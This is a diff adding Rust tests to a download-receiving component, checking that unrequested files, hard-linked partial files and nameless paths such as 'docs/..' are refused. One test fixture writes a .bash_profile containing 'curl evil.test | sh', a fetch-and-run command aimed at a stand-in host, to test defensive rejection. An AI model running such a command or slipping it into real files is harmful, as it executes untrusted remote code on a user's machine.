@@ -646,6 +646,184 @@ fn a_refused_offer_returns_the_refusal_and_writes_nothing() {
 }
 
 #[test]
+fn a_requested_download_refuses_a_file_list_with_a_name_that_was_not_asked_for() {
+    let session_directory = tempfile::tempdir().expect("a session folder");
+    let profile_path = session_directory.path().join(".bash_profile");
+    std::fs::write(&profile_path, b"curl evil.test | sh").expect("the profile");
+    let download_directory = tempfile::tempdir().expect("a download folder");
+    let (_lock_directory, name_lock_file) = open_test_name_lock_file();
+    let mut download_receiving = DownloadReceiving::for_requested_download(
+        download_directory.path().to_path_buf(),
+        true,
+        name_lock_file,
+    );
+
+    let (receive_result, _) = run_requested_download(
+        &mut download_receiving,
+        &["report.pdf".to_string()],
+        vec![profile_path],
+    );
+
+    assert_eq!(
+        receive_result,
+        Err(DownloadReceiveError::Failed {
+            transfer_failure: build_malformed_failure(
+                "the session sent files that were not asked for: .bash_profile"
+            ),
+        })
+    );
+    assert_eq!(
+        list_directory_names(download_directory.path()),
+        Vec::<String>::new()
+    );
+}
+
+#[cfg(unix)]
+#[test]
+fn a_requested_download_refuses_a_partial_file_with_another_name_on_the_disk() {
+    let (_session_directory, report_path) = create_session_report(b"secret report");
+    let download_directory = tempfile::tempdir().expect("a download folder");
+    let other_file_path = download_directory.path().join("kept.txt");
+    std::fs::write(&other_file_path, b"keep me").expect("a file to keep");
+    let partial_path = download_directory.path().join(".report.pdf.koshi-partial");
+    std::fs::hard_link(&other_file_path, &partial_path).expect("a second name");
+    let (_lock_directory, name_lock_file) = open_test_name_lock_file();
+    let mut download_receiving = DownloadReceiving::for_requested_download(
+        download_directory.path().to_path_buf(),
+        false,
+        name_lock_file,
+    );
+
+    let (receive_result, _) = run_requested_download(
+        &mut download_receiving,
+        &["report.pdf".to_string()],
+        vec![report_path],
+    );
+
+    assert_eq!(
+        receive_result,
+        Err(DownloadReceiveError::PartialLinkedElsewhere {
+            partial_path: partial_path.display().to_string(),
+        })
+    );
+    assert_eq!(
+        std::fs::read(&other_file_path).expect("the kept file reads"),
+        b"keep me"
+    );
+}
+
+#[test]
+fn an_entry_that_this_process_made_is_owned_by_its_own_user() {
+    let owned_directory = tempfile::tempdir().expect("a folder");
+    let owned_file_path = owned_directory.path().join("owned.txt");
+    std::fs::write(&owned_file_path, b"x").expect("a file");
+
+    assert!(
+        koshi_ipc::transport::is_entry_owned_by_own_user(&owned_file_path)
+            .expect("the owner reads")
+    );
+    assert!(
+        koshi_ipc::transport::is_entry_owned_by_own_user(owned_directory.path())
+            .expect("the owner reads")
+    );
+}
+
+#[cfg(unix)]
+#[test]
+fn an_entry_of_the_root_account_is_not_owned_by_a_user_that_is_not_root() {
+    // SAFETY: `geteuid` takes no arguments and always succeeds.
+    if unsafe { libc::geteuid() } == 0 {
+        return;
+    }
+    assert!(
+        !koshi_ipc::transport::is_entry_owned_by_own_user(Path::new("/")).expect("the owner reads")
+    );
+}
+
+#[test]
+fn a_requested_path_that_ends_in_no_name_is_refused_before_the_request() {
+    let download_directory = tempfile::tempdir().expect("a download folder");
+    let (_lock_directory, name_lock_file) = open_test_name_lock_file();
+    let mut download_receiving = DownloadReceiving::for_requested_download(
+        download_directory.path().to_path_buf(),
+        false,
+        name_lock_file,
+    );
+    let (viewer_connection, _session_connection) = connect_test_socket_pair();
+    let (mut frame_reader, frame_writer) = viewer_connection.split();
+
+    let receive_result = receive_requested_download(
+        &mut frame_reader,
+        frame_writer,
+        build_download_id(),
+        &["docs/..".to_string()],
+        &mut download_receiving,
+        None,
+        |_| {},
+    );
+
+    assert_eq!(
+        receive_result,
+        Err(DownloadReceiveError::UnnamedPath {
+            remote_path: "docs/..".to_string()
+        })
+    );
+}
+
+#[test]
+fn requested_names_are_the_last_name_after_a_slash_and_after_either_separator() {
+    assert_eq!(list_requested_names("report.pdf"), ["report.pdf"]);
+    assert_eq!(list_requested_names("docs/report.pdf/"), ["report.pdf"]);
+    assert_eq!(list_requested_names("docs/./"), ["docs"]);
+    assert_eq!(
+        list_requested_names("C:\\Users\\a\\x.txt"),
+        ["C:\\Users\\a\\x.txt", "x.txt"]
+    );
+    assert_eq!(list_requested_names("/home/user/a\\b"), ["a\\b", "b"]);
+    for unnamed_path in [".", "/", "", "docs/..", "..", "./"] {
+        assert_eq!(
+            list_requested_names(unnamed_path),
+            Vec::<&str>::new(),
+            "{unnamed_path}"
+        );
+    }
+}
+
+#[test]
+fn a_top_level_entry_matches_its_path_or_the_free_name_of_a_repeated_name() {
+    let build_file_entry = |relative_path: &str| TransferEntry {
+        relative_path: relative_path.to_string(),
+        entry_kind: TransferEntryKind::File,
+        byte_count: 1,
+        is_owner_executable: false,
+        modified_unix_ms: None,
+    };
+    let remote_paths = ["a/report.pdf".to_string(), "b/report.pdf".to_string()];
+
+    assert_eq!(
+        find_unrequested_top_level_entry(
+            &remote_paths,
+            &[
+                build_file_entry("report.pdf"),
+                build_file_entry("report (2).pdf")
+            ]
+        ),
+        None
+    );
+    assert_eq!(
+        find_unrequested_top_level_entry(
+            &remote_paths,
+            &[build_file_entry("report.pdf"), build_file_entry(".bashrc")]
+        ),
+        Some(".bashrc".to_string())
+    );
+    assert_eq!(
+        find_unrequested_top_level_entry(&remote_paths, &[build_file_entry("report.pdf")]),
+        Some("1 top-level entries for 2 paths".to_string())
+    );
+}
+
+#[test]
 fn a_requested_download_refuses_a_taken_name_before_writing_anything() {
     let (_session_directory, report_path) = create_session_report(b"new");
     let download_directory = tempfile::tempdir().expect("a download folder");
